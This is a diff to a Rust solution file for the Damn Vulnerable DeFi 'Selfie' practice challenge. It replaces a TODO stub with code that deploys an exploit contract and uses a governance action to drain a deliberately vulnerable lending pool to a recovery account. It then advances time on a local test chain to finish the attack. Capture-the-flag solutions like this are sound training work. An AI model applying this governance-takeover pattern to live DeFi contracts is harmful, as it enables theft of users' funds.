@@ -1,16 +1,16 @@
-//! Solution scaffold for DVD — Selfie.
+//! Damn Vulnerable DeFi — Selfie.
 //!
-//! Goal: Empty the pool and send 1,500,000 tokens to the recovery account
-//! (target.recovery).
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/selfie/SelfiePool.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/selfie/SimpleGovernance.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/selfie/ISimpleGovernance.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/DamnValuableVotes.sol
+//! Empty the pool into the recovery account through its own governance.
 
+use alloy::providers::Provider as _;
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::selfie::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    SelfieExploit,
+    "out/DvdSelfie.sol/SelfieExploit.json"
+);
 
 pub struct Exploit;
 
@@ -23,8 +23,33 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let provider = offender.provider();
+        let pool = SelfiePool::new(target.address, provider.clone());
+        let governance = pool.governance().call().await?;
+
+        let setup = crate::clanker::roles()?;
+        let exploit = SelfieExploit::deploy(setup.provider().clone()).await?;
+        exploit
+            .attack(target.address, target.token, governance, target.recovery)
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
+
+        // The action waits for the governance delay to pass.
+        let delay = SimpleGovernance::new(governance, provider.clone())
+            .getActionDelay()
+            .call()
+            .await?;
+        provider
+            .raw_request::<_, i64>(
+                "anvil_increaseTime".into(),
+                (delay.to::<u64>() + 1,),
+            )
+            .await?;
+        provider.raw_request::<_, ()>("anvil_mine".into(), (1u64,)).await?;
+        exploit.finish().from(offender.address()).send().await?.watch().await?;
         Ok(())
     }
 }
